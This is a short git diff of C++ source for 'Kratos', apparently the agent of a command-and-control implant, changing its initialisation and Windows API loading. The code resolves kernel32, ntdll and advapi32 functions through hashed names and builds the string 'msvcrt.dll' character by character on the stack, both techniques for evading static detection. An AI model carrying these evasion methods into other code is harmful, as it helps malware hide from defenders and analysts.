@@ -31,23 +31,27 @@ BOOL Kratos::Init() {
 	if( ! ParseConfig( ) ) {
 		return FALSE;
 	}
-	
+
 	if( ! this->Register( ) ) {
 		DEBUG_LOG("[!] Failed register");
 		return FALSE;
 	}
-	
 
-	
+
+
 	DEBUG_LOG("[*] Apis, Config, net init ran!");
 
 	return TRUE;
 }
 
 BOOL Kratos::LoadApis( ) {
-	DEBUG_LOG("[+] Loading APIS");
+
+
 	this->dlls.kernel32 = api::GetModule ( HASH_STRW ( L"KERNEL32.DLL" ) );
 	this->dlls.ntdll    = api::GetModule ( HASH_STRW ( L"NTDLL.DLL"    ) );
+
+
+
 
 
 	if ( this->dlls.kernel32 ) {
@@ -66,7 +70,26 @@ BOOL Kratos::LoadApis( ) {
 		this->apis.WaitForSingleObject   = ( decltype ( this->apis.WaitForSingleObject   ) ) api::GetProcAddress( this->dlls.kernel32, HASH_STRA( "WaitForSingleObject"    ) );
 	}
 	else { return FALSE; }
-	DEBUG_LOG( "[+] Loaded Kernel32" );
+
+	#ifdef DEBUG
+        CHAR buf2[ 11 ];
+		buf2[ 0 ]  = 'm';
+		buf2[ 1 ]  = 's';
+		buf2[ 2 ]  = 'v';
+		buf2[ 3 ]  = 'c';
+		buf2[ 4 ]  = 'r';
+		buf2[ 5 ]  = 't';
+		buf2[ 6 ]  = '.';
+		buf2[ 7 ]  = 'd';
+		buf2[ 8 ]  = 'l';
+		buf2[ 9 ]  = 'l';
+		buf2[ 10 ] = '\0';
+		HMODULE crt = this->apis.LoadLibraryA( buf2 );
+		if( crt) {
+		    this->apis.printf = ( decltype( this->apis.printf ) )api::GetProcAddress( crt, HASH_STRA( "printf" ) );
+		} else { return FALSE; }
+
+	#endif
 
 
 
@@ -106,8 +129,10 @@ BOOL Kratos::LoadApis( ) {
 		this->apis.GetUserNameW = ( decltype( this->apis.GetUserNameW ) ) api::GetProcAddress( this->dlls.Advapi32, HASH_STRA ( "GetUserNameW" ) );
 	}
 	else { return FALSE; }
+
+
+
 	DEBUG_LOG("[+] Loaded advapi32");
 
 	return TRUE;
 }
-
